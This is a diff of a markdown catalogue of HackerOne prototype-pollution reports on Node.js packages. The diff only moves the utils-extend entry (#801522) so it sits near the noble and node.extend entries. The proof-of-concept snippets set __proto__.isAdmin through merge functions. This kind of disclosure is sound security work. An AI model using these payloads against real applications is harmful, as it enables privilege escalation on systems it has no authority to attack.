@@ -220,18 +220,6 @@ extend(true, {}, payload2);
 console.log({}.isAdmin2); // true
 ```
 
-## #801522 [utils-extend] Prototype pollution  — nodejs-ecosystem — - — Modification of Assumed-Immutable Data (MAID)
-Source: `hackerone/reports/2020/801522.md` (https://hackerone.com/reports/801522)
-
-```
-const { extend } = require('utils-extend');
-const payload = '{"__proto__":{"isAdmin":true}}'
-const emptyObject = {}
-const pollutionObject = JSON.parse(payload);
-extend({}, pollutionObject)
-console.log(emptyObject.isAdmin)  // true
-```
-
 ## #390857 Prototype Pollution Vulnerability in noble Package — nodejs-ecosystem — - — None
 Source: `hackerone/reports/2021/390857.md` (https://hackerone.com/reports/390857)
 
@@ -247,6 +235,18 @@ console.log({}.x);
 
 ```
     noble.onServicesDiscover("__proto__", "x");
+```
+
+## #801522 [utils-extend] Prototype pollution  — nodejs-ecosystem — - — Modification of Assumed-Immutable Data (MAID)
+Source: `hackerone/reports/2020/801522.md` (https://hackerone.com/reports/801522)
+
+```
+const { extend } = require('utils-extend');
+const payload = '{"__proto__":{"isAdmin":true}}'
+const emptyObject = {}
+const pollutionObject = JSON.parse(payload);
+extend({}, pollutionObject)
+console.log(emptyObject.isAdmin)  // true
 ```
 
 ## #430831 Prototype pollution attack in node.extend — nodejs-ecosystem — - — Uncontrolled Resource Consumption
